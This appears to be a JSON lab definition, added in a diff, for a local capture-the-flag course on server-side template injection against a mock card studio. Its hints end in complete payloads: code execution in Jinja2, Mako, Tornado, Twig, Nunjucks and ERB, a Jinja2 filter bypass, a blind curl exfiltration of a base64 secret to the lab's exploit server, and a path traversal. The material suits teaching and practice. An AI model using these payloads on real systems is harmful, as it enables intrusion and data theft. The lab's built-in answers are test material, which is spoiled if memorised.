@@ -1,0 +1,192 @@
+{
+  "id": "ssti",
+  "order": 100,
+  "title": "Server-side template injection",
+  "flag_prefix": "ssti",
+  "app": "Confetti",
+  "app_kind": "a card and invitation studio",
+  "summary": "Ten tools that paste what you type into a template: Jinja2, Mako, Tornado, Twig, Nunjucks and ERB, in four languages. Find out which engine is behind each one, read its data, run code with it, and get past a block list, a blind renderer and a real sandbox.",
+  "stack": [
+    "PHP 8.3",
+    "Python 3 (Jinja2, Mako, Tornado)",
+    "Twig 3",
+    "Node (Nunjucks)",
+    "Ruby (ERB)"
+  ],
+  "compose": "ssti",
+  "services": [
+    {
+      "name": "Confetti",
+      "url": "http://127.0.0.1:8200"
+    },
+    {
+      "name": "Exploit server",
+      "url": "http://localhost:8201"
+    }
+  ],
+  "brief": [
+    "Confetti prints invitations, labels and newsletters. Every tool has one box for you to write in, and what you write is pasted into the tool's template before the template is rendered. Write template code, and the server runs it.",
+    "Each tool is rendered by its own small service, written in whatever language its author liked, and each service keeps the key of its printer in a file of its own. Work out what you are talking to, then make it read you the key."
+  ],
+  "rules": [
+    "In scope: everything on 127.0.0.1:8200. The exploit server on localhost:8201 is your own machine: it logs every request it receives.",
+    "Flags look like FLAG{ssti_xxxxxxxx} and are dealt again for every new container.",
+    "Start every tool the same way: {{7*7}}, ${7*7}, <%= 7*7 %>, {{7*'7'}}, and something broken on purpose. The answers and the error messages tell the engines apart.",
+    "You are meant to run code here. Each service runs under its own account and can read its own key only: a shell in one tool does not solve another.",
+    "Everything is scriptable: curl -s http://127.0.0.1:8200/api/TOOL --data-urlencode 'text=...' answers in JSON. /about says how the studio is built.",
+    "Broke a service? It restarts by itself in a second. `docker compose restart ssti` puts everything back. Flags and progress are kept."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "greeting",
+      "tier": "easy",
+      "points": 100,
+      "title": "Invitation",
+      "where": "/tool/greeting",
+      "objective": "The invitation template is handed the shop's settings, and the key of the print service is one of them. Make the card print it.",
+      "hints": [
+        "Type {{7*7}} as the guest's name. If the card says 49, your text is not data: it is part of the template.",
+        "A template can print any variable it was given. The page tells you what this one was given: the shop's settings. Guess the name of that variable: settings, config, shop...",
+        "{{ config }} prints the whole dictionary."
+      ],
+      "technique": "Detecting SSTI and reading the template's context (Jinja2)",
+      "ref": "#is-it-evaluated"
+    },
+    {
+      "id": "thanks",
+      "tier": "easy",
+      "points": 100,
+      "title": "Thank-you note",
+      "where": "/tool/thanks",
+      "objective": "Nothing useful is handed to this template. The key of the note printer is in a file, /srv/confetti/thanks/secret.txt. Read it.",
+      "hints": [
+        "{{7*7}} gives 49 again. Now {{7*'7'}}: the answer tells Jinja2 (7777777) from the engines that multiply numbers (49). A broken expression such as {{ nothing.here }} makes the error name the engine too.",
+        "Jinja2 templates are Python underneath. Every object leads to its class, every function to the globals of the module it was defined in, and one of Jinja2's own helpers was defined in a module that imports os.",
+        "{{ cycler.__init__.__globals__.os.popen('cat /srv/confetti/thanks/secret.txt').read() }}"
+      ],
+      "technique": "Jinja2: from the template to os.popen",
+      "ref": "#jinja2"
+    },
+    {
+      "id": "rsvp",
+      "tier": "medium",
+      "points": 200,
+      "title": "RSVP card",
+      "where": "/tool/rsvp",
+      "objective": "The oldest tool of the studio. Its key is in /srv/confetti/rsvp/secret.txt.",
+      "hints": [
+        "{{7*7}} comes back untouched. Try the other spellings: ${7*7}, <%= 7*7 %>, #{7*7}.",
+        "${7*7} gives 49, and breaking it (${ with nothing after) makes the error say mako.exceptions. In Mako, what goes between ${ and } is plain Python.",
+        "${open('/srv/confetti/rsvp/secret.txt').read()}"
+      ],
+      "technique": "Mako: ${ } is a Python expression",
+      "ref": "#mako-and-tornado"
+    },
+    {
+      "id": "countdown",
+      "tier": "medium",
+      "points": 200,
+      "title": "Countdown banner",
+      "where": "/tool/countdown",
+      "objective": "The banner is drawn by the widget server. It looks like the thank-you note, and the payload from the thank-you note does not work. Its key is in /srv/confetti/countdown/secret.txt.",
+      "hints": [
+        "{{7*7}} is 49 but {{ cycler }} is an error: not Jinja2. Break it with {{ and read the message: it mentions a file called <string>.generated.py.",
+        "That is Tornado, which compiles templates to Python. Its template language has a statement Jinja2 does not: {% import module %}.",
+        "{% import os %}{{ os.popen('cat /srv/confetti/countdown/secret.txt').read() }}"
+      ],
+      "technique": "Tornado templates: {% import os %}",
+      "ref": "#mako-and-tornado"
+    },
+    {
+      "id": "seating",
+      "tier": "medium",
+      "points": 200,
+      "title": "Seating card",
+      "where": "/tool/seating",
+      "objective": "Seating cards come from the print pipeline. Its key is in /srv/confetti/seating/secret.txt.",
+      "hints": [
+        "{{7*7}} is 49 and so is {{7*'7'}}: not Python. Break it with {{ and the error says Twig\\Error\\SyntaxError. This one is PHP.",
+        "Twig has no way to call a PHP function directly, but some of its filters take the name of a function to apply to every item of a list: map, filter, sort, reduce.",
+        "{{ ['cat /srv/confetti/seating/secret.txt']|map('system')|join }}"
+      ],
+      "technique": "Twig: a filter that takes a callable (map, filter) runs system()",
+      "ref": "#twig"
+    },
+    {
+      "id": "partypage",
+      "tier": "medium",
+      "points": 200,
+      "title": "Party page",
+      "where": "/tool/partypage",
+      "objective": "Party pages are made by the site builder. Its key is in /srv/confetti/partypage/secret.txt.",
+      "hints": [
+        "{{7*'7'}} is 49 and the errors start with (unknown path): Nunjucks, a JavaScript engine that copies Jinja2's syntax. Python tricks do nothing here.",
+        "In JavaScript every function has a constructor, and the constructor of a function is Function: it builds a new function from a string of code. Nunjucks gives templates a few functions of its own, such as range.",
+        "{{ range.constructor(\"return global.process.mainModule.require('child_process').execSync('cat /srv/confetti/partypage/secret.txt')\")() }}"
+      ],
+      "technique": "Nunjucks (Node): range.constructor is Function",
+      "ref": "#node"
+    },
+    {
+      "id": "labels",
+      "tier": "medium",
+      "points": 200,
+      "title": "Gift labels",
+      "where": "/tool/labels",
+      "objective": "The label printer has its own way of doing things. Its key is in /srv/confetti/labels/secret.txt.",
+      "hints": [
+        "Curly braces come back untouched. <%= 7*7 %> gives 49.",
+        "<%= %> with a syntax error names the engine: (erb). ERB runs Ruby.",
+        "<%= File.read('/srv/confetti/labels/secret.txt') %>, or a command between backticks: <%= `id` %>"
+      ],
+      "technique": "ERB: <%= %> is Ruby",
+      "ref": "#ruby"
+    },
+    {
+      "id": "signature",
+      "tier": "hard",
+      "points": 300,
+      "title": "Signature",
+      "where": "/tool/signature",
+      "objective": "Jinja2 again, behind a list of forbidden characters and words: no dot, no underscore, no square brackets, no os, no popen. Its key is in /srv/confetti/signature/secret.txt. The file name has a dot in it too.",
+      "hints": [
+        "Find out what is refused, one piece at a time: {{ a.b }}, {{ a['b'] }}, {{ x__y }}, the word config. {{7*7}} still works, so expressions are allowed: only some characters and words are not.",
+        "Jinja2 can reach an attribute without a dot: the attr filter, x|attr('name'). And inside a string, \\x5f is an underscore, \\x2e a dot, \\x6f an o: the filter looks at what you typed, the engine at what it means.",
+        "{{ lipsum|attr('\\x5f\\x5fglobals\\x5f\\x5f')|attr('get')('\\x6fs')|attr('p\\x6fpen')('cat /srv/confetti/signature/secret\\x2etxt')|attr('read')() }}"
+      ],
+      "technique": "Jinja2 filter bypass: |attr() and \\x escapes instead of dots, underscores and brackets",
+      "ref": "#getting-past-filters-in-jinja2"
+    },
+    {
+      "id": "reminder",
+      "tier": "hard",
+      "points": 300,
+      "title": "Reminder email",
+      "where": "/tool/reminder",
+      "objective": "The reminder is rendered when it is sent, and all you ever get back is \"Queued\". Its key is in /srv/confetti/reminder/secret.txt.",
+      "hints": [
+        "Whatever you send, good or broken, the answer is the same. First prove that your template runs at all, without seeing it: make it wait. {{ cycler.__init__.__globals__.os.popen('sleep 3').read() }}",
+        "It runs. Now the output has to leave by another door. The service can make HTTP requests, and the exploit server on localhost:8201 logs every request it receives, query string included.",
+        "{{ cycler.__init__.__globals__.os.popen('curl -s \"http://localhost:8201/leak?d=$(base64 -w0 /srv/confetti/reminder/secret.txt)\"').read() }}, then read the log of the exploit server and decode the base64."
+      ],
+      "technique": "Blind SSTI: confirmed by a delay, exfiltrated out of band",
+      "ref": "#no-output"
+    },
+    {
+      "id": "newsletter",
+      "tier": "final",
+      "points": 500,
+      "title": "Newsletter",
+      "where": "/tool/newsletter",
+      "objective": "After everything that happened to the other tools, the newsletter runs its templates in Jinja2's sandbox. No payload from this lab gets through it. Its key is in /srv/confetti/newsletter/secret.txt, one folder above the snippets that fmt.partial() includes. Read it.",
+      "hints": [
+        "{{ ''.__class__.__mro__ }} gives jinja2.exceptions.SecurityError. The sandbox is real: stop looking for a way to the interpreter and look at what the template is allowed to use. The page lists the variables.",
+        "{{ fmt }} prints what the helper can do. partial(name) reads a file from the partials folder. Ask it for ../secret.txt and read the error: it shows the path it really tried.",
+        "The helper removes ../ once, from left to right, and does not look again. Write it so that removing it leaves it behind: {{ fmt.partial('....//secret.txt') }}"
+      ],
+      "technique": "A sandbox that holds, and a helper that does not: path traversal past a single replace",
+      "ref": "#a-sandbox"
+    }
+  ]
+}
